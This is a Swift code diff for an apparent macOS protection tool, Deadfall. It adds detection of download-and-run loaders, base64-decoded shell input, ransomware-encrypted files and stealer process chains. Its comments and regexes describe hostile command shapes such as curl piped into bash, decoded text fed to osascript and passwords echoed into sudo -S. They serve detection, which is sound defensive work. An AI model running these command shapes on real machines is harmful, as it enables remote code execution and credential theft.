+    /// sudo's own options, before the command it runs: -u root's value is skipped.
+    static func sudoFlags(_ words: [String]) -> [String] {
+        var out: [String] = [], i = 0
+        while i < words.count, words[i].hasPrefix("-"), words[i] != "--" {
+            out.append(words[i])
+            i += ["-u", "-g", "-h", "-p", "-C", "-D", "-R", "-r", "-t", "-T", "-U", "--user", "--group", "--prompt"].contains(words[i]) ? 2 : 1
+        }
+        return out
+    }
+    /// security's command, after its own options (-q, -v, -i, -p prompt).
+    static func securityVerb(_ words: [String]) -> String {
+        var i = 0
+        while i < words.count, words[i].hasPrefix("-") { i += words[i] == "-p" ? 2 : 1 }
+        return i < words.count ? words[i] : ""
+    }
+    /// The files curl is told to send: -T, --upload-file, -d @file and its kin, --json @file, -F name=@file or =<file.
+    static func uploads(_ words: [String]) -> [String] {
+        var out: [String] = [], i = 0
+        let long: Set = ["--upload-file", "--data", "--data-binary", "--data-ascii", "--data-urlencode", "--json", "--form"]
+        while i < words.count {
+            let w = words[i]; i += 1
+            var flag = "", value: String?
+            if long.contains(w) { flag = w; value = i < words.count ? words[i] : nil; i += 1 }
+            else if w.hasPrefix("-"), !w.hasPrefix("--"), let k = w.dropFirst().firstIndex(where: { "TdF".contains($0) }) {
+                // Short flags run together (-sT file, -T/tmp/x): the value is what follows the letter, or the next word.
+                flag = "-" + String(w[k])
+                let rest = w[w.index(after: k)...]
+                if !rest.isEmpty { value = String(rest) } else { value = i < words.count ? words[i] : nil; i += 1 }
+            }
+            guard let v = value?.trimmingCharacters(in: CharacterSet(charactersIn: "'\"")) else { continue }
+            if ["-T", "--upload-file"].contains(flag) { if v != "-" { out.append(v) } }
+            else if ["-F", "--form"].contains(flag) {
+                if let r = v.range(of: "=@") ?? v.range(of: "=<") { out.append(String(v[r.upperBound...].prefix { $0 != ";" })) }
+            } else if let at = v.firstIndex(of: "@"), !v[..<at].contains("="), v.index(after: at) < v.endIndex, v[v.index(after: at)...] != "-" {
+                out.append(String(v[v.index(after: at)...]))
+            }
+        }
+        return out
+    }
+
     /// Script Editor, or an app made from an AppleScript, running a script's shell commands.
     static func scriptHost(_ p: Proc) -> Bool {
-        (p.platform && p.exe.hasSuffix("/Script Editor.app/Contents/MacOS/Script Editor")) || p.exe.hasSuffix(".app/Contents/MacOS/applet")
+        (p.platform && ["/Script Editor.app/Contents/MacOS/Script Editor", "/Automator.app/Contents/MacOS/Automator"].contains(where: p.exe.hasSuffix))
+            || p.exe.hasSuffix(".app/Contents/MacOS/applet") || p.exe.hasSuffix(".app/Contents/MacOS/Automator Application Stub")
     }
 
     /// Started by its own app: the program and the one that started it sit in the same .app bundle.
@@ -723,28 +927,36 @@ extension Engine {
                     detail: how + " Paste-this-into-Terminal attacks and fake installers start this way. If you didn't just start an installer you trust, end it.",
                     freeze: true, target: t.exe)
         }
-        let interpreter = (t.platform && Self.shells.contains(t.name)) || t.name == "osascript"
+        let interpreter = (t.platform && Self.shells.contains(t.tool)) || t.tool == "osascript"
         // Joining separate processes by group only where you're at a terminal: a script run by launchd, cron or a menu bar
         // app keeps all its commands in one group, so a fetch and a later heredoc fed to osascript would look like a pipe.
         // An official installer's group runs what it fetches itself (rustup runs curl --help, Deno curls its version).
         // Limit: a script you run in Terminal that saves $(curl …) and feeds a heredoc to a shell within 2 s still looks
         // like a pipe, and curl URL | (sleep 3; bash) is past the window; matching the pipe itself needs exec's fd list.
-        let join = t.tty && !chains.isTrusted(t.group, now)
+        // Script Editor and AppleScript apps run a lure's commands with no terminal, each pipe in their group: joined too.
+        var joined: Bool?
+        func join() -> Bool {
+            if let joined { return joined }
+            let j = !chains.isTrusted(t.group, now) && (t.tty || ancestry(t.ppid).contains(where: Self.scriptHost))
+            joined = j
+            return j
+        }
+        if let (from, into) = Loader.unpacks(t.tool, words, cwd: cwd) { chains.unpacked(from, into: into, t, now) }
         var command: String?
-        if t.name == "curl" || t.name == "wget" {
-            let f = Loader.Fetch(words, cwd: cwd, wget: t.name == "wget")
+        if Loader.fetchers.contains(t.tool) {
+            let f = Loader.Fetch(words, cwd: cwd, wget: t.tool == "wget")
             guard !f.urls.isEmpty else { return nil }                                  // curl --help, curl -V
             chains.fetched(f, t, now)
             if f.official {
                 if f.toStdout && chains.recentReader(t.group, now) { chains.trust(t.group, now) }
                 return nil
             }
-            if join && f.toStdout && chains.recentReader(t.group, now) { return hit("\(t.name) fetched \(f.shown) and a shell is running it as it arrives.") }
-        } else if t.name == "base64", words.contains(where: { ["-d", "-D", "--decode"].contains($0) }) {
+            if f.toStdout && chains.recentReader(t.group, now) && join() { return hit("\(t.name) fetched \(f.shown) and a shell is running it as it arrives.") }
+        } else if Loader.decodes(t.tool, words) {
             chains.decoded(t.group, now)
-            if join && chains.recentReader(t.group, now) { return hit("Text decoded from base64 is going straight into a shell.") }
-        } else if interpreter || t.name == "sudo" {
-            let (name, rest) = t.name == "sudo" ? Loader.wrapped(words) : (t.name, words)
+            if chains.recentReader(t.group, now) && join() { return hit("Text decoded from base64 is going straight into a shell.") }
+        } else if interpreter || t.tool == "sudo" {
+            let (name, rest) = t.tool == "sudo" ? Loader.wrapped(words) : (t.tool, words)
             // Not a shell that leads its own group: that's a prompt (a terminal's login shell, tmux, VS Code, a shell you
             // started by hand), and its group is where the rc files' own $(curl …) run. The end of a pipe never leads it.
             if Loader.interpreters.contains(name), Loader.readsStdin(name, rest, script: script), t.pid != t.group {
@@ -752,9 +964,9 @@ extension Engine {
                 if let f = chains.recentFetch(group: t.group, now) {
                     // Only an official script actually piped into a shell trusts the group, not just fetching its address.
                     if f.fetch.official { chains.trust(t.group, now) }
-                    else if join { return hit("\(name) is running what \(f.tool) fetched from \(f.fetch.shown).") }
+                    else if join() { return hit("\(name) is running what \(f.tool) fetched from \(f.fetch.shown).") }
                 }
-                if join && chains.recentDecode(t.group, now) { return hit("\(name) is running text decoded from base64.") }
+                if chains.recentDecode(t.group, now) && join() { return hit("\(name) is running text decoded from base64.") }
             }
             if name == "osascript" {
                 // AppleScript loaders hide the shell command inside do shell script "…".
@@ -783,9 +995,13 @@ extension Engine {
         // A file curl or wget just wrote to a temporary folder ($TMPDIR too), ~/Library, ~/.cache or ~/.local, made runnable
         // and run in the same group, or by the same shell: at a prompt each command of `a && b && c` gets a group of its own.
         // Limit: `curl URL > /tmp/x` typed at a prompt isn't joined: the redirect never reaches curl's arguments.
+        // Also any hidden folder in your home, straight in your home, and for a program with no developer signature, anywhere.
         let home = cfg.home.hasSuffix("/") ? cfg.home : cfg.home + "/"
+        let unsigned = !t.platform && t.teamID.isEmpty
         for path in [t.exe, script, interpreter ? Loader.operand(args) : nil].compactMap({ $0 }).map(Loader.real)
-        where ["/private/tmp/", "/private/var/tmp/", "/private/var/folders/", "/Users/Shared/", home + "Library/", home + ".cache/", home + ".local/"].contains(where: path.hasPrefix) {
+        where ["/private/tmp/", "/private/var/tmp/", "/private/var/folders/", "/Users/Shared/", home + "Library/", home + ".cache/", home + ".local/"].contains(where: path.hasPrefix)
+            || (path.hasPrefix(home) && { let rest = path.dropFirst(home.count); return rest.hasPrefix(".") || rest.contains("/.") || !rest.contains("/") }())
+            || (unsigned && path == Loader.real(t.exe)) {
             if let f = chains.wrote(path, group: t.group, ppid: t.ppid, now) { return hit("It runs \(path), which \(f.tool) downloaded from \(f.fetch.shown) moments ago.") }
         }
         return nil
@@ -801,6 +1017,25 @@ final class ChainWatch {
     static let run: TimeInterval = 120          // curl -o, chmod +x, run
     private var fetches: [Seen] = []
     private var readers: [Int32: Date] = [:], decodes: [Int32: Date] = [:], trusted: [Int32: Date] = [:], once: [String: Date] = [:]
+    private var unmarked: [String: Date] = [:]
+
+    /// Files, or folders, a script took the download mark off: what runs from them is still a download for a day.
+    // Limit: kept in memory, so a helper restart forgets them.
+    func stripped(_ paths: [String], _ now: Date) {
+        unmarked = unmarked.filter { now.timeIntervalSince($0.value) < 86_400 }
+        guard unmarked.count < 512 else { return }
+        for p in paths.prefix(64) { unmarked[p.hasSuffix("/") ? String(p.dropLast()) : p] = now }
+    }
+    func wasStripped(_ path: String, _ now: Date) -> Bool {
+        unmarked.contains { now.timeIntervalSince($0.value) < 86_400 && (path == $0.key || path.hasPrefix($0.key + "/")) }
+    }
+    /// An archive a download just wrote, unpacked: what's in the folder it went to counts as downloaded too.
+    func unpacked(_ archive: String, into dir: String, _ t: Proc, _ now: Date) {
+        guard let f = wrote(archive, group: t.group, ppid: t.ppid, now) else { return }
+        var fetch = f.fetch
+        fetch.outputs = [dir.hasSuffix("/") ? dir : dir + "/"]
+        fetches.append(Seen(fetch: fetch, tool: f.tool, group: f.group, ppid: f.ppid, at: now))
+    }
 
     func fetched(_ f: Loader.Fetch, _ t: Proc, _ now: Date) {
         fetches = fetches.filter { now.timeIntervalSince($0.at) < Self.run } + [Seen(fetch: f, tool: t.name, group: t.group, ppid: t.ppid, at: now)]
@@ -823,7 +1058,7 @@ final class ChainWatch {
     func wrote(_ path: String, group g: Int32, ppid p: Int32, _ now: Date) -> Seen? {
         guard g > 1, !isTrusted(g, now) else { return nil }
         return fetches.last { ($0.group == g || (p > 1 && $0.ppid == p)) && !isTrusted($0.group, now) && !$0.fetch.official
-            && $0.fetch.outputs.contains(path) && fresh($0.at, now, Self.run) }
+            && $0.fetch.outputs.contains { $0 == path || ($0.hasSuffix("/") && path.hasPrefix($0)) } && fresh($0.at, now, Self.run) }
     }
     /// True the first time a key is seen in a minute.
     func first(_ key: String, _ now: Date) -> Bool {
@@ -848,6 +1083,40 @@ enum Loader {
     // Limit: perl, python3, `script -q /dev/null bash` and `env bash` aren't joined across processes (python3 - is how
     // Poetry installs); the paste guard names perl and python, and sh -c text with them in it is scanned.
     static let interpreters: Set<String> = ["sh", "bash", "zsh", "dash", "ksh", "osascript"]
+    /// Long options an official one-liner may carry.
+    static let plainLong: Set<String> = ["--fail", "--silent", "--show-error", "--location", "--proto", "--tlsv1.2", "--tlsv1.3", "--compressed",
+                                         "--progress-bar", "--quiet", "--https-only", "--no-verbose", "--fail-with-body"]
+    static let fetchers: Set<String> = ["curl", "wget", "nscurl"]
+
+    /// Text decoded into something runnable: base64 -d, openssl base64 -d, xxd -r.
+    static func decodes(_ tool: String, _ w: [String]) -> Bool {
+        switch tool {
+        case "base64": return w.contains { ["-d", "-D", "--decode"].contains($0) }
+        case "openssl": return w.contains("-d") && w.contains { ["base64", "-base64", "-a", "-A", "enc"].contains($0) }
+        case "xxd": return w.contains { $0.hasPrefix("-") && !$0.hasPrefix("--") && $0.contains("r") }
+        default: return false
+        }
+    }
+
+    /// An archive unpacked, and the folder it goes to: unzip a.zip [-d dir], ditto -x a.zip dir, tar -xf a.tgz [-C dir].
+    static func unpacks(_ tool: String, _ w: [String], cwd: String) -> (String, String)? {
+        func place(_ p: String) -> String { real(p.hasPrefix("/") ? p : cwd + "/" + (p.hasPrefix("./") ? String(p.dropFirst(2)) : p)) }
+        func after(_ f: String) -> String? { w.firstIndex(of: f).flatMap { $0 + 1 < w.count ? w[$0 + 1] : nil } }
+        let plain = w.filter { !$0.hasPrefix("-") }
+        switch tool {
+        case "unzip":
+            guard let a = plain.first else { return nil }
+            return (place(a), place(after("-d") ?? cwd))
+        case "ditto":
+            guard w.contains(where: { $0.hasPrefix("-") && !$0.hasPrefix("--") && $0.contains("x") }), plain.count >= 2 else { return nil }
+            return (place(plain[plain.count - 2]), place(plain[plain.count - 1]))
+        case "tar":
+            guard let first = w.first, !first.hasPrefix("--"), first.contains("x") else { return nil }
+            guard let a = first.hasSuffix("f") && w.count > 1 ? w[1] : after("-f") ?? after("--file") else { return nil }
+            return (place(a), place(after("-C") ?? cwd))
+        default: return nil
+        }
+    }
 
     struct Fetch {
         var urls: [String] = [], outputs: [String] = [], toStdout = true, official = false
@@ -855,7 +1124,7 @@ enum Loader {
 
         /// curl's or wget's words after its name: where it fetches from, where it writes, and whether it's only an official installer.
         init(_ words: [String], cwd: String = "", wget: Bool = false) {
-            var other: [String] = [], out: [String] = [], remote = wget, i = 0
+            var other: [String] = [], out: [String] = [], remote = wget, odd = false, i = 0
             while i < words.count {
                 let w = words[i]; i += 1
                 if w.contains("://") { urls.append(w) }
@@ -866,8 +1135,12 @@ enum Loader {
                     if ["--output", "--output-document"].contains(w), i < words.count { out.append(words[i]); i += 1 }
                     else if w.hasPrefix("--output=") || w.hasPrefix("--output-document=") { out.append(String(w.drop { $0 != "=" }.dropFirst())) }
                     else if w == "--remote-name" { remote = true }
+                    else if !Loader.plainLong.contains(w) { odd = true }
                 } else if w.hasPrefix("-") && w.count > 1 {
                     let flags = w.dropFirst()
+                    // -K- reads more addresses from the input, -x a proxy, -k skips the certificate: none in an official one-liner.
+                    let cut = flags.firstIndex(of: wget ? "O" : "o") ?? flags.endIndex
+                    if !flags[..<cut].allSatisfy({ (wget ? "qnv" : "fsSLqv#").contains($0) }) { odd = true }
                     if let k = flags.firstIndex(of: wget ? "O" : "o") {
                         let rest = flags[flags.index(after: k)...]
                         if !rest.isEmpty { out.append(String(rest)) } else if i < words.count { out.append(words[i]); i += 1 }
@@ -878,7 +1151,7 @@ enum Loader {
             if out.isEmpty && remote, let u = urls.first.flatMap(URL.init(string:)) { out = [u.lastPathComponent.isEmpty || u.lastPathComponent == "/" ? "index.html" : u.lastPathComponent] }
             toStdout = out.isEmpty || out == ["-"]
             outputs = out.filter { $0 != "-" }.map { Loader.real(place($0)) }
-            official = urls.count == 1 && Loader.isOfficial(urls[0]) && other.allSatisfy { $0 == "=https" }      // --proto '=https'
+            official = !odd && urls.count == 1 && Loader.isOfficial(urls[0]) && other.allSatisfy { $0 == "=https" }      // --proto '=https'
         }
     }
 
@@ -941,7 +1214,7 @@ enum Loader {
         // bash -c "$(curl -fsSL URL)", bash <(curl -s URL), bash <<< "$(curl …)", eval "$(curl …)", source <(curl …):
         // the download is the script.
         // Limit: curl URL | (sleep 3; bash) isn't read here: the ; splits it before the pipe is seen.
-        for c in captures(#"(?:sh|bash|zsh|eval|source|(?:^|[\s;&|(])\.)\s+(?:-c\s+)?(?:<<<\s*)?["']?(?:\$\(|<\()\s*((?:\S*/)?(?:curl|wget)\s[^)]*)\)"#, in: cmd) {
+        for c in captures(#"(?:sh|bash|zsh|eval|source|(?:^|[\s;&|(])\.)\s+(?:-c\s+)?(?:<<<\s*)?["']?(?:\$\(|<\()\s*((?:\S*/)?(?:curl|wget|nscurl)\s[^)]*)\)"#, in: cmd) {
             let w = words(Substring(c))
             fetches.append(Fetch(Array(w.dropFirst()), cwd: cwd, wget: base(w[0]) == "wget"))
         }
@@ -953,11 +1226,11 @@ enum Loader {
                 let (tool, rest) = base(first) == "sudo" ? wrapped(Array(s.dropFirst())) : (base(first), Array(s.dropFirst()))
                 let next = k + 1 < stages.count ? stages[k + 1] : []
                 let into = next.first.map { base($0) == "sudo" ? wrapped(Array(next.dropFirst())).0 : base($0) }.map(interpreters.contains) ?? false
-                if tool == "curl" || tool == "wget" {
+                if fetchers.contains(tool) {
                     let f = Fetch(rest, cwd: cwd, wget: tool == "wget")
                     if into { fetches.append(f) }
                     written.formUnion(f.outputs)
-                } else if tool == "base64", rest.contains(where: { ["-d", "-D", "--decode"].contains($0) }), into {
+                } else if decodes(tool, rest), into {
                     decoded = true
                 } else if [first, rest.first ?? ""].prefix(interpreters.contains(tool) ? 2 : 1).contains(where: {
                     written.contains(real($0)) || written.contains(real(cwd + "/" + ($0.hasPrefix("./") ? String($0.dropFirst(2)) : $0)))
@@ -1076,8 +1349,10 @@ extension Engine {
         }
 
         // Root writing the marker opens the window for the script that wrote it.
+        // Written, not read (anything as root can open it to look), and by a shell: Deadfall's scripts write it with `: >`.
+        let wrote = ((event["open"] as? [String: Any])?["fflag"] as? Int ?? 0) & 0x2 != 0 || (event["close"] as? [String: Any])?["modified"] as? Bool == true
         if let f = (event["open"] as? [String: Any])?["file"] ?? (event["close"] as? [String: Any])?["target"],
-           path(f) == markerPath, actor.euid == 0, actor.group > 1 {
+           path(f) == markerPath, actor.euid == 0, actor.group > 1, wrote, actor.platform, sealed(actor.exe), Self.shells.contains(actor.tool) {
             applyingGroups[actor.group] = now.addingTimeInterval(120)
             return nil
         }
@@ -1099,10 +1374,10 @@ extension Engine {
             var t = Proc(exec["target"] as? [String: Any])
             t.args = args
             let sub = args.dropFirst().first?.lowercased() ?? ""
-            guard Self.controlTools.contains(t.name), args.dropFirst().joined(separator: " ").lowercased().contains("deadfall"),
+            guard Self.controlTools.contains(t.tool), args.dropFirst().joined(separator: " ").lowercased().contains("deadfall"),
                   !applying(t, now),
-                  !(t.name == "launchctl" && ["asuser", "print", "list", "blame", "help", "version"].contains(sub)),     // asuser: how the helper reopens the app
-                  !(t.name == "defaults" && !args.contains(where: { ["write", "delete", "rename", "import"].contains($0) }))
+                  !(t.tool == "launchctl" && ["asuser", "print", "list", "blame", "help", "version"].contains(sub)),     // asuser: how the helper reopens the app
+                  !(t.tool == "defaults" && !args.contains(where: { ["write", "delete", "rename", "import"].contains($0) }))
             else { return nil }
             return hit(t, "\(t.name) was used against Deadfall", "\(masked(args).joined(separator: " ")) tries to stop or change Deadfall from outside it. Deadfall froze what ran it.", target: t.exe)
         }
@@ -1248,13 +1523,15 @@ func procAt(_ pid: Int32) -> Proc {
 
 // MARK: - Ransomware
 
-/// Counts, per process, files in the user's folders that were just written and now read as ciphertext.
+/// Counts, per process group, files in the user's folders that were just written and now read as ciphertext.
 final class WriteWatch {
     static let window: TimeInterval = 20
     static let threshold = 8
     /// Apple tools a ransomware script can drive. Other Apple processes (Photos, iCloud) are trusted.
     static let scriptable: Set<String> = ["openssl", "python3", "perl", "ruby", "osascript", "node", "bash", "sh", "zsh",
                                           "cp", "ditto", "dd", "cat", "tee", "aa"]
+    /// Formats that aren't compressed: a header of one of these on a scrambled body is ransomware dressing its output up.
+    static let plainMagics: [[UInt8]] = [Array("SQLite format 3".utf8), [0xCF, 0xFA, 0xED, 0xFE], [0xCA, 0xFE, 0xBA, 0xBE]]
     /// File formats that are compressed by design, so high entropy is normal. Checked against the first bytes.
     static let magics: [[UInt8]] = [
         [0x50, 0x4B], [0x1F, 0x8B], [0x89, 0x50, 0x4E, 0x47], [0xFF, 0xD8, 0xFF], [0x37, 0x7A, 0xBC, 0xAF],
@@ -1286,8 +1563,27 @@ final class WriteWatch {
         let n = read(fd, &buf, buf.count)
         guard n >= 2048 else { return false }            // entropy of fewer bytes is too noisy
         let head = buf.prefix(n)
-        if magics.contains(where: head.starts(with:)) || head.dropFirst(4).starts(with: Array("ftyp".utf8)) { return false }
-        return entropy(head) > 7.8                        // random data scores ~7.95 at 4 KB; text and code score under 6
+        if plainMagics.contains(where: head.starts(with:)) { return entropy(head.dropFirst(64)) > 7.8 }
+        if magics.contains(where: head.starts(with:)) || head.dropFirst(4).starts(with: Array("ftyp".utf8)) { return !genuine(head) }
+        let e = entropy(head)                             // random data scores ~7.95 at 4 KB; text and code score under 6
+        if e > 7.8 { return true }
+        // Encrypting only every other block leaves the start readable: a text file that's random halfway through.
+        guard e < 6, st.st_size >= 65_536 else { return false }
+        let m = pread(fd, &buf, buf.count, off_t(st.st_size / 2))
+        return m >= 2048 && entropy(buf.prefix(m)) > 7.8
+    }
+
+    /// A compressed format's header that holds up: a zip entry's name is text, a PNG's first chunk is IHDR. A header
+    /// stuck on random data, to pass as one, doesn't.
+    static func genuine(_ head: ArraySlice<UInt8>) -> Bool {
+        let b = Array(head)
+        if b.starts(with: [0x50, 0x4B, 3, 4]) {
+            guard b.count > 30 else { return false }
+            let n = Int(b[26]) | Int(b[27]) << 8
+            return n > 0 && n <= 512 && 30 + n <= b.count && b[30..<(30 + n)].allSatisfy { $0 >= 0x20 && $0 != 0x7F }
+        }
+        if b.starts(with: [0x89, 0x50, 0x4E, 0x47]) { return b.count > 16 && Array(b[12..<16]) == Array("IHDR".utf8) }
+        return true
     }
 
     static func entropy(_ bytes: ArraySlice<UInt8>) -> Double {
@@ -1401,12 +1697,82 @@ func freeze(_ p: Proc, orGroup: Bool = false) -> (Bool, Int32, String) {
 
 let iso = ISO8601DateFormatter()
 
-/// Appends as root without following a symlink planted in place of the log.
-func append(_ path: String, _ data: Data) {
-    let fd = Darwin.open(path, O_WRONLY | O_APPEND | O_CREAT | O_NOFOLLOW | O_CLOEXEC, 0o644)
-    guard fd >= 0 else { return }
+/// Catches whose program is usually a tool someone else is driving.
+let climbRules: Set<String> = ["decoy", "guarded-file", "browser-credentials", "notes-grab", "fake-password-prompt", "password-check",
+                               "browser-key", "finder-file-grab", "archive-upload", "ransomware", "loader", "tamper"]
+
+/// What started a caught tool, when it's a script or a program with no developer of the same account, outside the group
+/// that was just frozen: a stealer that moves each helper into a group of its own (setsid) would otherwise go on and
+/// start the next one. Up to three steps, and never past a terminal (you), an app with a developer's signature, one of
+/// macOS's own programs that isn't a shell or tool, launchd, or anything Deadfall never freezes.
+func freezeAbove(_ p: Proc, group: Int32, uid: uid_t) -> [Kin] {
+    var out: [Kin] = [], pid = p.ppid
+    for _ in 0..<3 {
+        guard pid > 1, let k = kinAt(pid), k.uid == uid, k.group != group, !hasTTY(pid) else { break }
+        let a = procAt(pid)
+        guard climbs(a), !isProtected(a), a.exe != selfExe, kill(pid, SIGSTOP) == 0 else { break }
+        var frozen = k
+        frozen.exe = a.exe
+        out.append(frozen)
+        pid = k.ppid
+    }
+    return out
+}
+/// A shell or one of Apple's tools a script drives, or a program with no developer's signature: what a stealer runs as.
+func climbs(_ a: Proc) -> Bool {
+    a.platform ? sealed(a.exe) && (Engine.shells.contains(a.tool) || Engine.stealerTools.contains(a.tool)) : a.teamID.isEmpty
+}
+/// Whether a process has a terminal: then it's in your session at a prompt, not a script launchd started.
+func hasTTY(_ pid: Int32) -> Bool {
+    var info = proc_bsdinfo()
+    let size = Int32(MemoryLayout<proc_bsdinfo>.size)
+    return proc_pidinfo(pid, PROC_PIDTBSDINFO, 0, &info, size) == size && info.e_tdev != UInt32.max && info.e_tdev != 0
+}
+
+/// Appends as root without following a symlink planted in place of the log. False when it couldn't.
+@discardableResult
+func append(_ path: String, _ data: Data) -> Bool {
+    let fd = Darwin.open(path, O_WRONLY | O_APPEND | O_CREAT | O_NOFOLLOW | O_CLOEXEC, 0o600)
+    guard fd >= 0 else { return false }
     defer { close(fd) }
-    _ = data.withUnsafeBytes { write(fd, $0.baseAddress, $0.count) }
+    privatize(fd, uid: cfg.uid)
+    return data.withUnsafeBytes { write(fd, $0.baseAddress, $0.count) } == data.count
+}
+
+/// What's in a file only you should read (what ran in your account, your guards and trusted apps): root's, closed to
+/// every other account, with read access for you alone. Every account on the Mac could read the catch log before.
+func privatize(_ fd: Int32, uid: uid_t) {
+    var st = stat()
+    guard uid != 0, fstat(fd, &st) == 0, st.st_mode & S_IFMT == S_IFREG, st.st_uid == geteuid() else { return }
+    let current = acl_get_fd_np(fd, ACL_TYPE_EXTENDED)
+    if let current { acl_free(UnsafeMutableRawPointer(current)) }
+    guard st.st_mode & 0o077 != 0 || current == nil else { return }
+    _ = fchmod(fd, 0o600)
+    var id = uuid_t(0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0)
+    var acl: acl_t? = acl_init(1)
+    guard withUnsafeMutableBytes(of: &id, { mbrUIDToUUID(uid, $0.baseAddress!.assumingMemoryBound(to: UInt8.self)) }) == 0, let made = acl else { return }
+    defer { acl_free(UnsafeMutableRawPointer(made)) }
+    var entry: acl_entry_t?, perms: acl_permset_t?
+    guard acl_create_entry(&acl, &entry) == 0, let entry, acl_set_tag_type(entry, ACL_EXTENDED_ALLOW) == 0,
+          withUnsafePointer(to: &id, { acl_set_qualifier(entry, $0) }) == 0,
+          acl_get_permset(entry, &perms) == 0, let perms, acl_add_perm(perms, ACL_READ_DATA) == 0, acl_set_permset(entry, perms) == 0 else { return }
+    _ = acl_set_fd_np(fd, acl!, ACL_TYPE_EXTENDED)
+}
+@_silgen_name("mbr_uid_to_uuid") func mbrUIDToUUID(_ uid: uid_t, _ uu: UnsafeMutablePointer<UInt8>) -> Int32
+func privatize(_ path: String, uid: uid_t) {
+    let fd = Darwin.open(path, O_RDONLY | O_NOFOLLOW | O_NONBLOCK | O_CLOEXEC)
+    guard fd >= 0 else { return }
+    privatize(fd, uid: uid)
+    close(fd)
+}
+
+/// Why Deadfall can't do its job right now, for the app to show: the catch log can't be written, or events were dropped.
+let problemLock = NSLock()
+var recordProblem = "", streamProblem = ""
+func problems() -> String? {
+    problemLock.lock(); defer { problemLock.unlock() }
+    let p = [recordProblem, streamProblem].filter { !$0.isEmpty }.joined(separator: " ")
+    return p.isEmpty ? nil : p
 }
 
 /// Root writes here, so it must be a real directory only root can write to.
@@ -1502,10 +1868,14 @@ func stillFrozen(_ pid: Int32) -> Bool {
 }
 
 func record(_ fields: [String: Any]) {
-    if var data = try? JSONSerialization.data(withJSONObject: fields) {
-        data.append(0x0A)
-        append(incidentsPath, data)
-    }
+    guard var data = try? JSONSerialization.data(withJSONObject: fields) else { return }
+    data.append(0x0A)
+    let ok = supportDirIsSafe() && append(incidentsPath, data)
+    // A catch that can't be written never reaches the app: say so where it looks, and in the helper's own log.
+    let why = ok ? "" : "Deadfall can't write its list of catches (\(String(cString: strerror(errno)))), so the app won't show new ones. Restart protection, or check the disk isn't full."
+    if !ok { FileHandle.standardError.write(Data("deadfalld: \(why) Lost: \(fields["title"] as? String ?? "")\n".utf8)) }
+    problemLock.lock(); let changed = recordProblem != why; recordProblem = why; problemLock.unlock()
+    if changed { writeStatus("running", problems() ?? "") }
 }
 
 /// A critical alert about Deadfall itself, not tied to a process. Also written to /Library/Logs/deadfalld.log.
@@ -1527,7 +1897,7 @@ func respond(_ cfg: Config, _ p: Proc, _ v: Verdict) {
     }
     if v.resume > 1 { kill(v.resume, SIGCONT) }
     let mode = responseMode(cfg)
-    if v.freeze && mode != "alert" { (froze, id, scope) = freeze(p, orGroup: v.rule == "tamper") }
+    if v.freeze && mode != "alert" { (froze, id, scope) = freeze(p, orGroup: v.rule == "tamper" || v.rule == "ransomware") }
     // What it set loose, and on a theft what it was packing: before anything slower, while the window is shortest.
     var kin: [Kin] = [], held: [Held] = []
     // A repeat catch of a group already frozen (events it made just before the freeze, read after it) adds nothing: its
@@ -1536,6 +1906,7 @@ func respond(_ cfg: Config, _ p: Proc, _ v: Verdict) {
     if froze && scope != "scripts" && !repeatHit {
         let roots = scope == "group" ? liveProcesses().filter { $0.group == id } : [kinAt(id)].compactMap { $0 }
         kin = freezeFamily(roots)
+        if scope == "group", climbRules.contains(v.rule) { kin += freezeAbove(p, group: id, uid: realUser(p.pid) ?? cfg.uid) }
         if lockRules.contains(v.rule) {
             held = lockStaged(roots + kin) { path in
                 cfg.decoys.contains(path) || cfg.guards.contains { path == $0.root || ($0.root.hasSuffix("/") && path.hasPrefix($0.root)) }
@@ -1562,7 +1933,8 @@ func respond(_ cfg: Config, _ p: Proc, _ v: Verdict) {
     if let r = story.responsible { fields["responsible"] = r }
     if !kin.isEmpty { fields["family"] = kin.map(\.record) }
     if !held.isEmpty { fields["held"] = held.map(\.record) }
-    if v.rule == "first-run" { fields["cdhash"] = p.cdhash }            // what Let it continue approves
+    // What Let it continue approves, and what trusting a program with no developer pins it to: the code that was caught.
+    if !p.cdhash.isEmpty { fields["cdhash"] = p.cdhash }
     record(fields)
     if action == "frozen" && cfg.endAfter > 0 {
         let caughtAt = Int64(Date().timeIntervalSince1970 * 1e6)
@@ -1603,6 +1975,7 @@ extension Engine {
         "decoy": "opened a decoy that only something hunting for passwords would look for",
         "guarded-file": "read a file you guarded without being the app it belongs to",
         "browser-credentials": "read a browser's saved passwords or cookies without being that browser",
+        "notes-grab": "read your notes without being Notes or an app you installed",
         "fake-password-prompt": "showed a fake password prompt to capture your login password",
         "password-check": "tested a password against your Mac account",
         "browser-key": "asked the keychain for the key that unlocks your browser's saved passwords",
@@ -1673,7 +2046,7 @@ enum Mask {
     /// The same inside a command string, as sh -c or osascript's do shell script gets it: a secret-named flag's value,
     /// those tools' passwords, the password dscl authonly tests, and AppleScript's password "…".
     static let inline = re("(" + [#"\s--?"# + name + #"\s+"#, #"\b(?:"# + tools.sorted().joined(separator: "|") + #")\b[^;|&\n]*?\s-[pk]\s+"#,
-                                  #"\bauthonly\s+"# + value + #"\s+"#, #"\bpassword\s+(?=\\?")"#].joined(separator: "|") + ")" + value)
+                                  #"\bauthonly\s+"# + value + #"\s+"#, #"\bdscl\b[^;|&\n]*?\s-P\s+"#, #"\bpassword\s+(?=\\?")"#].joined(separator: "|") + ")" + value)
     /// echo '<password>' | sudo -S: what's echoed into sudo -S is the password.
     static let piped = re(#"(\b(?:echo|printf)\s)(?:'[^']*'|"[^"]*"|[^;|&\n'"])*(\|\s*sudo\s(?:\s*-\w+)*?\s*-\w*S)"#, anyCase: false)
     static let userinfo = re(#"(://[^/:@\s]+:)[^@/\s]+@"#)                                       // https://me:pw@host
@@ -1690,8 +2063,8 @@ enum Mask {
 }
 
 /// Arguments fit for the catch log: anything that looks like a secret becomes •••, and long ones are cut short.
-/// Limit: shape-based, so a secret in a shape it doesn't know (a bare password as an argument) is kept. Every account
-/// on this Mac can read the log, so arguments stay out of what goes to Telegram and Obsidian.
+/// Limit: shape-based, so a secret in a shape it doesn't know (a bare password as an argument) is kept. So arguments
+/// stay out of what goes to Telegram and Obsidian.
 func masked(_ raw: [String]) -> [String] {
     // Only the first 160 are kept; masking 40 more first means a secret cut in half there is still caught. Counted in
     // Unicode scalars before any pattern runs: one letter with thousands of accents on it is a single Character, and
@@ -1705,7 +2078,7 @@ func masked(_ raw: [String]) -> [String] {
         let prev = k > 0 ? args[k - 1] : ""
         var s = arg
